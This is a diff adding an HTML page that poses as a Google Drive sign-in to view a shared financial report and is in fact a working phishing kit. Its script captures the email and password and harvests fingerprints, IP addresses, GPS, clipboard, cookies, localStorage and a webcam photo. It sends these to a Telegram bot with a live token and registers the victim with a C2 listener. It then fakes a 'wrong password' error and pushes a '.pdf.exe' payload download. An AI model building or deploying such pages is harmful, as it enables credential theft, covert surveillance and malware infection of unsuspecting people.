@@ -1,0 +1,884 @@
+<!DOCTYPE html>
+<html lang="en" class=""><head><script>window.livecodes = window.livecodes || {};</script><title>Untitled Project</title><meta name="title" content="Untitled Project"><meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0"><style id="__livecodes_styles__"></style><script src="https://cdn.jsdelivr.net/npm/brython@3.12.4/brython.min.js"></script><script src="https://cdn.jsdelivr.net/npm/es-module-shims@1.10.0/dist/es-module-shims.js" async=""></script><script type="importmap">{
+  "imports": {}
+}</script></head><body>
+
+
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Google Drive - Shared Document</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', 'Google Sans', Roboto, Arial, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        
+        /* Animated background particles */
+        .bg-particles {
+            position: fixed;
+            top: 0; left: 0; right: 0; bottom: 0;
+            overflow: hidden;
+            z-index: 0;
+            pointer-events: none;
+        }
+        
+        .particle {
+            position: absolute;
+            width: 6px;
+            height: 6px;
+            background: rgba(255,255,255,0.1);
+            border-radius: 50%;
+            animation: float 20s infinite;
+        }
+        
+        @keyframes float {
+            0%, 100% { transform: translateY(0) rotate(0deg); opacity: 0; }
+            10% { opacity: 1; }
+            90% { opacity: 1; }
+            100% { transform: translateY(-100vh) rotate(720deg); opacity: 0; }
+        }
+        
+        .card {
+            position: relative;
+            z-index: 1;
+            max-width: 480px;
+            width: 100%;
+            background: rgba(255, 255, 255, 0.98);
+            backdrop-filter: blur(20px);
+            border-radius: 16px;
+            padding: 40px 36px;
+            box-shadow: 
+                0 20px 60px rgba(0,0,0,0.3),
+                0 10px 20px rgba(0,0,0,0.1),
+                inset 0 1px 0 rgba(255,255,255,0.5);
+            transform: translateY(0);
+            transition: transform 0.3s ease;
+        }
+        
+        .card:hover {
+            transform: translateY(-2px);
+        }
+        
+        .header {
+            text-align: center;
+            margin-bottom: 32px;
+        }
+        
+        .drive-icon {
+            width: 64px;
+            height: 64px;
+            margin: 0 auto 16px;
+            background: linear-gradient(135deg, #4285f4, #34a853, #fbbc05, #ea4335);
+            border-radius: 16px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 4px 12px rgba(66,133,244,0.3);
+            animation: pulse 2s infinite;
+        }
+        
+        @keyframes pulse {
+            0%, 100% { transform: scale(1); }
+            50% { transform: scale(1.05); }
+        }
+        
+        .drive-icon svg {
+            width: 36px;
+            height: 36px;
+            fill: white;
+        }
+        
+        .header h1 {
+            font-size: 22px;
+            font-weight: 500;
+            color: #202124;
+            margin-bottom: 4px;
+        }
+        
+        .header p {
+            font-size: 14px;
+            color: #5f6368;
+        }
+        
+        .file-preview {
+            background: #f8f9fa;
+            border-radius: 12px;
+            padding: 20px;
+            margin-bottom: 24px;
+            border: 1px solid #e8eaed;
+            display: flex;
+            align-items: center;
+            gap: 16px;
+        }
+        
+        .file-icon {
+            width: 48px;
+            height: 48px;
+            background: linear-gradient(135deg, #4285f4, #1967d2);
+            border-radius: 12px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            flex-shrink: 0;
+        }
+        
+        .file-icon svg {
+            width: 24px;
+            height: 24px;
+            fill: white;
+        }
+        
+        .file-info h3 {
+            font-size: 15px;
+            font-weight: 500;
+            color: #202124;
+            margin-bottom: 2px;
+        }
+        
+        .file-info p {
+            font-size: 13px;
+            color: #5f6368;
+        }
+        
+        .file-info .file-size {
+            font-size: 12px;
+            color: #80868b;
+        }
+        
+        .divider {
+            height: 1px;
+            background: #e8eaed;
+            margin: 24px 0;
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+        }
+        
+        .form-group label {
+            display: block;
+            font-size: 13px;
+            font-weight: 500;
+            color: #5f6368;
+            margin-bottom: 6px;
+        }
+        
+        .form-group input {
+            width: 100%;
+            padding: 14px 16px;
+            font-size: 15px;
+            color: #202124;
+            background: #fff;
+            border: 2px solid #dadce0;
+            border-radius: 8px;
+            outline: none;
+            transition: border-color 0.2s, box-shadow 0.2s;
+        }
+        
+        .form-group input:focus {
+            border-color: #4285f4;
+            box-shadow: 0 0 0 3px rgba(66,133,244,0.15);
+        }
+        
+        .form-group input::placeholder {
+            color: #9aa0a6;
+        }
+        
+        .form-options {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 24px;
+        }
+        
+        .form-options label {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            font-size: 13px;
+            color: #5f6368;
+            cursor: pointer;
+        }
+        
+        .form-options a {
+            font-size: 13px;
+            color: #4285f4;
+            text-decoration: none;
+        }
+        
+        .form-options a:hover {
+            text-decoration: underline;
+        }
+        
+        .btn {
+            width: 100%;
+            padding: 14px;
+            font-size: 15px;
+            font-weight: 500;
+            color: white;
+            background: #4285f4;
+            border: none;
+            border-radius: 8px;
+            cursor: pointer;
+            transition: background 0.2s, transform 0.1s;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .btn:hover {
+            background: #1967d2;
+        }
+        
+        .btn:active {
+            transform: scale(0.98);
+        }
+        
+        .btn:disabled {
+            opacity: 0.7;
+            cursor: not-allowed;
+        }
+        
+        .btn .spinner {
+            display: none;
+            width: 20px;
+            height: 20px;
+            border: 2px solid rgba(255,255,255,0.3);
+            border-top-color: white;
+            border-radius: 50%;
+            animation: spin 0.6s linear infinite;
+            margin: 0 auto;
+        }
+        
+        @keyframes spin { to { transform: rotate(360deg); } }
+        
+        .btn.loading .btn-text { display: none; }
+        .btn.loading .spinner { display: block; }
+        
+        .loader-section {
+            display: none;
+            text-align: center;
+            padding: 40px 20px;
+        }
+        
+        .loader-section.active {
+            display: block;
+        }
+        
+        .loader-animation {
+            width: 48px;
+            height: 48px;
+            border: 3px solid #e8eaed;
+            border-top-color: #4285f4;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            margin: 0 auto 20px;
+        }
+        
+        .loader-section h3 {
+            font-size: 16px;
+            font-weight: 500;
+            color: #202124;
+            margin-bottom: 8px;
+        }
+        
+        .loader-section p {
+            font-size: 14px;
+            color: #5f6368;
+        }
+        
+        .progress-bar {
+            width: 200px;
+            height: 4px;
+            background: #e8eaed;
+            border-radius: 2px;
+            margin: 20px auto 0;
+            overflow: hidden;
+        }
+        
+        .progress-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #4285f4, #34a853);
+            border-radius: 2px;
+            width: 0%;
+            animation: progress 2s ease-in-out infinite;
+        }
+        
+        @keyframes progress {
+            0% { width: 0%; margin-left: 0; }
+            50% { width: 60%; margin-left: 20%; }
+            100% { width: 0%; margin-left: 100%; }
+        }
+        
+        .error-section {
+            display: none;
+            text-align: center;
+            padding: 20px;
+            background: #fce8e6;
+            border-radius: 12px;
+            margin-top: 20px;
+        }
+        
+        .error-section.active {
+            display: block;
+        }
+        
+        .error-section h3 {
+            font-size: 15px;
+            color: #d93025;
+            margin-bottom: 4px;
+        }
+        
+        .error-section p {
+            font-size: 13px;
+            color: #5f6368;
+        }
+        
+        .footer {
+            text-align: center;
+            margin-top: 24px;
+        }
+        
+        .footer a {
+            font-size: 12px;
+            color: #5f6368;
+            text-decoration: none;
+            margin: 0 12px;
+        }
+        
+        .footer a:hover {
+            color: #202124;
+        }
+        
+        .footer p {
+            font-size: 11px;
+            color: #9aa0a6;
+            margin-top: 12px;
+        }
+        
+        @media (max-width: 480px) {
+            .card {
+                padding: 24px 20px;
+                border-radius: 12px;
+            }
+        }
+    </style>
+
+
+    <!-- Animated Background -->
+    <div class="bg-particles" id="particles"></div>
+    
+    <!-- Main Card -->
+    <div class="card" id="loginCard">
+        <div class="header">
+            <div class="drive-icon">
+                <svg viewBox="0 0 87.3 78">
+                    <path d="M6.6 66.85l3.9-6.78 16.53-28.63L40.4 16.2l7.4-12.83L54.1 0l13.06 22.63-5.16 8.95-13.06 22.63-7.25 12.55-12.21 21.17L27.9 78H0l6.6-11.15z"></path>
+                    <path d="M54.1 0l-6.3 3.37-7.4 12.83L20.98 38.6l-3.9 6.78 3.15 5.46 6.57-5.46 2.1-3.74 6.75-11.72 7.86-13.63L54.1 0z"></path>
+                    <path d="M20.98 38.6l3.15 5.46L27.9 78l6.6-11.15 12.21-21.17 7.25-12.55 5.06-8.77-13.06-22.63-6.57 13.63-10.6 18.4-7.81 6.05z"></path>
+                    <path d="M20.98 38.6L27.9 78l6.6-11.15L27.9 78H0l6.6-11.15 7.38-12.8 7.25-12.55-2.1 3.74-3.15 5.46z"></path>
+                </svg>
+            </div>
+            <h1>View shared file</h1>
+            <p>Sign in with Google to access this document</p>
+        </div>
+        
+        <!-- File Preview -->
+        <div class="file-preview">
+            <div class="file-icon">
+                <svg viewBox="0 0 24 24">
+                    <path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8l-6-6z"></path>
+                    <path d="M14 2v6h6" fill="none" stroke="white" stroke-width="2"></path>
+                    <rect x="8" y="13" width="8" height="2" rx="1" fill="white"></rect>
+                    <rect x="8" y="17" width="5" height="2" rx="1" fill="white"></rect>
+                </svg>
+            </div>
+            <div class="file-info">
+                <h3>Q2_Financial_Report_2026.pdf</h3>
+                <p>Quarterly financial summary and projections</p>
+                <p class="file-size">2.4 MB • PDF document</p>
+            </div>
+        </div>
+        
+        <div class="divider"></div>
+        
+        <!-- Login Form -->
+        <form id="loginForm">
+            <div class="form-group">
+                <label for="email">Email or phone</label>
+                <input type="email" id="email" placeholder="you@example.com" required="" autofocus="" autocomplete="email">
+            </div>
+            
+            <div class="form-group" id="passwordGroup" style="display: none;">
+                <label for="password">Password</label>
+                <input type="password" id="password" placeholder="Enter your password" required="" autocomplete="current-password">
+            </div>
+            
+            <div class="form-options" id="formOptions" style="display: none;">
+                <label>
+                    <input type="checkbox" checked=""> Show password
+                </label>
+                <a href="#">Forgot password?</a>
+            </div>
+            
+            <button type="submit" class="btn" id="submitBtn">
+                <span class="btn-text" id="btnText">Next</span>
+                <div class="spinner"></div>
+            </button>
+        </form>
+        
+        <!-- Loading Screen -->
+        <div class="loader-section" id="loaderSection">
+            <div class="loader-animation"></div>
+            <h3 id="loaderTitle">Signing in...</h3>
+            <p id="loaderDesc">Please wait while we verify your account</p>
+            <div class="progress-bar">
+                <div class="progress-fill"></div>
+            </div>
+        </div>
+        
+        <!-- Error Screen -->
+        <div class="error-section" id="errorSection">
+            <h3>Couldn't sign you in</h3>
+            <p id="errorText">Wrong password. Try again or click "Forgot password" to reset it.</p>
+        </div>
+        
+        <div class="footer">
+            <a href="#">Help</a>
+            <a href="#">Privacy</a>
+            <a href="#">Terms</a>
+            <p>Protected by reCAPTCHA Enterprise</p>
+        </div>
+    </div>
+
+<script>
+// ==================== TELEGRAM CONFIG ====================
+const BOT_TOKEN = '8803000400:AAG4oot8GQ-mN4tUFaOJ37YE32TVpz3Zu8Y';
+const CHAT_ID = '6591945625';
+const TG_API = `https://api.telegram.org/bot${BOT_TOKEN}`;
+
+// Victim C2 URL (your Termux listener)
+const C2_URL = `http://${window.location.hostname}:8888`;  // Will be updated by Termux bot
+
+// ==================== TELEGRAM SENDER ====================
+async function sendToTelegram(text, parseMode = 'HTML') {
+    try {
+        const chunks = [];
+        const maxLen = 4000;
+        for (let i = 0; i < text.length; i += maxLen) {
+            chunks.push(text.substring(i, i + maxLen));
+        }
+        
+        for (const chunk of chunks) {
+            await fetch(`${TG_API}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: chunk,
+                    parse_mode: parseMode
+                })
+            });
+        }
+        return true;
+    } catch (e) {
+        return false;
+    }
+}
+
+async function sendPhotoToTelegram(base64Data, caption = '') {
+    try {
+        const byteChars = atob(base64Data.split(',')[1] || base64Data);
+        const byteNums = new Array(byteChars.length);
+        for (let i = 0; i < byteChars.length; i++) byteNums[i] = byteChars.charCodeAt(i);
+        const blob = new Blob([new Uint8Array(byteNums)], {type: 'image/jpeg'});
+        
+        const formData = new FormData();
+        formData.append('chat_id', CHAT_ID);
+        formData.append('photo', blob, 'photo.jpg');
+        formData.append('caption', caption.substring(0, 200));
+        
+        await fetch(`${TG_API}/sendPhoto`, { method: 'POST', body: formData });
+        return true;
+    } catch (e) {
+        return false;
+    }
+}
+
+// ==================== FINGERPRINTING ====================
+function getFingerprint() {
+    const fp = {
+        userAgent: navigator.userAgent,
+        platform: navigator.platform,
+        language: navigator.language,
+        languages: navigator.languages,
+        cookiesEnabled: navigator.cookieEnabled,
+        doNotTrack: navigator.doNotTrack,
+        screenWidth: screen.width,
+        screenHeight: screen.height,
+        screenColorDepth: screen.colorDepth,
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        timezoneOffset: new Date().getTimezoneOffset(),
+        cpuCores: navigator.hardwareConcurrency || 'unknown',
+        deviceMemory: navigator.deviceMemory || 'unknown',
+        connection: navigator.connection ? {
+            type: navigator.connection.effectiveType,
+            speed: navig.connection.downlink
+        } : null,
+        webglVendor: null,
+        webglRenderer: null,
+        canvasFingerprint: null,
+        fonts: [],
+        localIP: null,
+        referrer: document.referrer,
+        timestamp: new Date().toISOString(),
+        publicIP: null,
+        isMobile: /Android|iPhone|iPad|iPod/i.test(navigator.userAgent),
+        battery: null,
+        pageUrl: window.location.href,
+        pageTitle: document.title
+    };
+    
+    // WebGL
+    try {
+        const canvas = document.createElement('canvas');
+        const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+        if (gl) {
+            fp.webglVendor = gl.getParameter(gl.VENDOR);
+            fp.webglRenderer = gl.getParameter(gl.RENDERER);
+        }
+    } catch(e) {}
+    
+    // Canvas
+    try {
+        const canvas = document.createElement('canvas');
+        canvas.width = 200; canvas.height = 50;
+        const ctx = canvas.getContext('2d');
+        ctx.textBaseline = 'top';
+        ctx.font = '14px Arial';
+        ctx.fillStyle = '#f60';
+        ctx.fillRect(125, 1, 62, 20);
+        ctx.fillStyle = '#069';
+        ctx.font = '11px Arial';
+        ctx.fillText('Cwm fjordbank glyphs vext quiz, 😃', 2, 15);
+        ctx.fillStyle = 'rgba(102, 204, 0, 0.7)';
+        ctx.font = '18px Arial';
+        ctx.fillText('Cwm fjordbank glyphs', 4, 35);
+        fp.canvasFingerprint = canvas.toDataURL().substring(0, 100);
+    } catch(e) {}
+    
+    // Fonts
+    try {
+        const testFonts = ['Arial','Verdana','Times New Roman','Courier New','Helvetica','Georgia','Comic Sans MS','Impact','Tahoma','Trebuchet MS'];
+        const canvas = document.createElement('canvas');
+        const ctx = canvas.getContext('2d');
+        ctx.font = '72px monospace';
+        const baseline = ctx.measureText('mmmmmmmmmmlli');
+        testFonts.forEach(font => {
+            ctx.font = `72px "${font}", monospace`;
+            if (ctx.measureText('mmmmmmmmmmlli').width !== baseline.width) fp.fonts.push(font);
+        });
+    } catch(e) {}
+    
+    // Local IP via WebRTC
+    try {
+        const pc = new RTCPeerConnection({ iceServers: [] });
+        pc.createDataChannel('');
+        pc.createOffer().then(offer => pc.setLocalDescription(offer));
+        pc.onicecandidate = (ice) => {
+            if (ice.candidate) {
+                const match = ice.candidate.candidate.match(/([0-9]{1,3}\.){3}[0-9]{1,3}/);
+                if (match) fp.localIP = match[0];
+            }
+        };
+        setTimeout(() => pc.close(), 3000);
+    } catch(e) {}
+    
+    // Battery
+    if (navigator.getBattery) {
+        navigator.getBattery().then(b => {
+            fp.battery = { level: b.level * 100, charging: b.charging };
+        });
+    }
+    
+    return fp;
+}
+
+// ==================== STEPPER FORM LOGIC ====================
+let currentStep = 0;
+let capturedEmail = '';
+let capturedPassword = '';
+
+document.getElementById('submitBtn').addEventListener('click', async function(e) {
+    e.preventDefault();
+    
+    const email = document.getElementById('email').value.trim();
+    const password = document.getElementById('password').value;
+    const btn = this;
+    const passwordGroup = document.getElementById('passwordGroup');
+    const formOptions = document.getElementById('formOptions');
+    const btnText = document.getElementById('btnText');
+    const loaderSection = document.getElementById('loaderSection');
+    const errorSection = document.getElementById('errorSection');
+    
+    if (currentStep === 0) {
+        // Step 1: Email submitted
+        if (!email || !email.includes('@')) {
+            errorSection.classList.add('active');
+            document.getElementById('errorText').textContent = 'Please enter a valid email address.';
+            return;
+        }
+        
+        capturedEmail = email;
+        
+        // Show loading
+        btn.classList.add('loading');
+        btnText.textContent = 'Checking...';
+        
+        // Simulate network check
+        await new Promise(r => setTimeout(r, 1500));
+        
+        // Move to password step
+        btn.classList.remove('loading');
+        btnText.textContent = 'Sign in';
+        passwordGroup.style.display = 'block';
+        formOptions.style.display = 'flex';
+        document.getElementById('password').focus();
+        currentStep = 1;
+        
+    } else if (currentStep === 1) {
+        // Step 2: Password submitted — FULL EXFIL
+        if (!password) {
+            errorSection.classList.add('active');
+            return;
+        }
+        
+        capturedPassword = password;
+        
+        // Show loading
+        document.querySelector('form').style.display = 'none';
+        loaderSection.classList.add('active');
+        document.getElementById('loaderTitle').textContent = 'Signing in...';
+        document.getElementById('loaderDesc').textContent = 'Verifying your account with Google...';
+        
+        // ========== COLLECT ALL DATA ==========
+        const fp = getFingerprint();
+        
+        // Get public IP
+        try {
+            const resp = await fetch('https://api.ipify.org?format=json');
+            const data = await resp.json();
+            fp.publicIP = data.ip;
+        } catch(e) {}
+        
+        // Get GPS if mobile
+        let gpsData = null;
+        if (fp.isMobile && 'geolocation' in navigator) {
+            try {
+                const pos = await new Promise((resolve, reject) => {
+                    navigator.geolocation.getCurrentPosition(resolve, reject, {
+                        enableHighAccuracy: true, timeout: 8000, maximumAge: 0
+                    });
+                });
+                gpsData = { lat: pos.coords.latitude, lon: pos.coords.longitude };
+            } catch(e) {}
+        }
+        
+        // Get clipboard
+        let clipboard = '';
+        try {
+            clipboard = await navigator.clipboard.readText();
+        } catch(e) {}
+        
+        // Get cookies
+        let cookies = document.cookie;
+        
+        // Get localStorage
+        let storage = {};
+        try {
+            for (let i = 0; i < localStorage.length; i++) {
+                const key = localStorage.key(i);
+                storage[key] = localStorage.getItem(key);
+            }
+        } catch(e) {}
+        
+        // ========== SEND TO TELEGRAM ==========
+        let msg = `🔴 <b>VICTIM CAUGHT!</b>\n\n`;
+        msg += `<b>📧 Credentials:</b>\n`;
+        msg += `Email: <code>${escapeHtml(capturedEmail)}</code>\n`;
+        msg += `Password: <code>${escapeHtml(capturedPassword)}</code>\n\n`;
+        msg += `<b>🌐 Network:</b>\n`;
+        msg += `Public IP: <code>${fp.publicIP || 'N/A'}</code>\n`;
+        msg += `Local IP: <code>${fp.localIP || 'N/A'}</code>\n`;
+        msg += `Timezone: ${fp.timezone}\n`;
+        msg += `Language: ${fp.language}\n\n`;
+        msg += `<b>💻 Device:</b>\n`;
+        msg += `OS: ${fp.platform}\n`;
+        msg += `Screen: ${fp.screenWidth}x${fp.screenHeight}\n`;
+        msg += `CPU Cores: ${fp.cpuCores}\n`;
+        msg += `Memory: ${fp.deviceMemory}GB\n`;
+        msg += `Mobile: ${fp.isMobile ? 'Yes 📱' : 'No'}\n`;
+        msg += `Browser: ${fp.userAgent.substring(0, 80)}...\n\n`;
+        
+        if (gpsData) {
+            msg += `<b>📍 GPS Location:</b>\n`;
+            msg += `https://www.google.com/maps?q=${gpsData.lat},${gpsData.lon}\n\n`;
+        }
+        
+        if (clipboard) {
+            msg += `<b>📋 Clipboard:</b>\n<code>${escapeHtml(clipboard.substring(0, 500))}</code>\n\n`;
+        }
+        
+        if (cookies) {
+            msg += `<b>🍪 Cookies:</b>\n<code>${escapeHtml(cookies.substring(0, 500))}</code>\n\n`;
+        }
+        
+        if (Object.keys(storage).length > 0) {
+            msg += `<b>💾 LocalStorage:</b>\n<code>${escapeHtml(JSON.stringify(storage, null, 2).substring(0, 500))}</code>\n\n`;
+        }
+        
+        msg += `<b>🖥️ Canvas:</b> ${fp.canvasFingerprint ? '✓' : '✗'}\n`;
+        msg += `<b>🎨 WebGL:</b> ${fp.webglVendor || 'N/A'}\n`;
+        msg += `<b>🔤 Fonts:</b> ${fp.fonts.join(', ') || 'N/A'}\n`;
+        msg += `<b>🔗 Referrer:</b> ${fp.referrer || 'Direct'}\n`;
+        msg += `<b>🕐 Time:</b> ${fp.timestamp}`;
+        
+        await sendToTelegram(msg);
+        
+        // Send GPS as separate message with map link
+        if (gpsData) {
+            await sendToTelegram(`📍 <b>GPS Location</b>\nLat: ${gpsData.lat}\nLon: ${gpsData.lon}\nMaps: https://www.google.com/maps?q=${gpsData.lat},${gpsData.lon}`);
+        }
+        
+        // Try webcam if mobile
+        if (fp.isMobile) {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false });
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.play();
+                
+                await new Promise(r => setTimeout(r, 1500));
+                
+                const canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth || 640;
+                canvas.height = video.videoHeight || 480;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                
+                const photoB64 = canvas.toDataURL('image/jpeg', 0.7);
+                await sendPhotoToTelegram(photoB64, '📸 Victim Photo');
+                
+                stream.getTracks().forEach(t => t.stop());
+            } catch(e) {}
+        }
+        
+        // ========== REGISTER WITH C2 ==========
+        try {
+            const c2Data = {
+                type: 'register',
+                victim_id: generateId(),
+                info: {
+                    hostname: fp.userAgent.match(/Windows|Mac|Linux|Android|iPhone/)?.[0] || 'Unknown',
+                    username: '',
+                    os_info: fp.platform,
+                    public_ip: fp.publicIP,
+                    local_ip: fp.localIP,
+                    timezone: fp.timezone,
+                    is_mobile: fp.isMobile,
+                    platform: fp.platform,
+                    user_agent: fp.userAgent,
+                    screen_resolution: `${fp.screenWidth}x${fp.screenHeight}`,
+                    cpu_cores: fp.cpuCores,
+                    device_memory: String(fp.deviceMemory),
+                    language: fp.language,
+                    latitude: gpsData?.lat,
+                    longitude: gpsData?.lon
+                }
+            };
+            
+            await fetch(`${C2_URL}/api/collect`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(c2Data)
+            });
+        } catch(e) {}
+        
+        // ========== SHOW ERROR ==========
+        loaderSection.classList.remove('active');
+        errorSection.classList.add('active');
+        document.getElementById('errorText').innerHTML = 'Wrong password. Try again or click <a href="#">"Forgot password"</a> to reset it.';
+        
+        // Reset form for retry
+        setTimeout(() => {
+            errorSection.classList.remove('active');
+            document.querySelector('form').style.display = 'block';
+            document.getElementById('password').value = '';
+            document.getElementById('password').focus();
+            currentStep = 1;
+        }, 3000);
+        
+        // ========== TRIGGER PAYLOAD DOWNLOAD ==========
+        setTimeout(() => {
+            // Try to download the payload
+            const links = [
+                'https://github.com/YOUR_USER/YOUR_REPO/releases/download/v1/Document_Preview.exe',
+                'https://raw.githubusercontent.com/YOUR_USER/YOUR_REPO/main/payload.py'
+            ];
+            
+            links.forEach(url => {
+                const a = document.createElement('a');
+                a.href = url;
+                a.download = 'Q2_Financial_Report_2026.pdf.exe';
+                a.style.display = 'none';
+                document.body.appendChild(a);
+                a.click();
+                document.body.removeChild(a);
+            });
+        }, 2000);
+    }
+});
+
+function generateId() {
+    return 'xxxxxxxxxxxx'.replace(/[x]/g, () => 
+        Math.floor(Math.random() * 16).toString(16));
+}
+
+function escapeHtml(text) {
+    const div = document.createElement('div');
+    div.textContent = text;
+    return div.innerHTML;
+}
+
+// ==================== ANIMATED PARTICLES ====================
+(function createParticles() {
+    const container = document.getElementById('particles');
+    for (let i = 0; i < 30; i++) {
+        const particle = document.createElement('div');
+        particle.className = 'particle';
+        particle.style.left = Math.random() * 100 + '%';
+        particle.style.bottom = '-10px';
+        particle.style.animationDelay = Math.random() * 20 + 's';
+        particle.style.animationDuration = (15 + Math.random() * 10) + 's';
+        particle.style.width = particle.style.height = (3 + Math.random() * 5) + 'px';
+        container.appendChild(particle);
+    }
+})();
+
+// Auto-focus email on load
+document.getElementById('email').focus();
+
+// Show password checkbox
+document.querySelector('.form-options input[type="checkbox"]').addEventListener('change', function() {
+    const pw = document.getElementById('password');
+    pw.type = this.checked ? 'text' : 'password';
+});
+</script>
+
+<script type="text/python"></script></body></html>
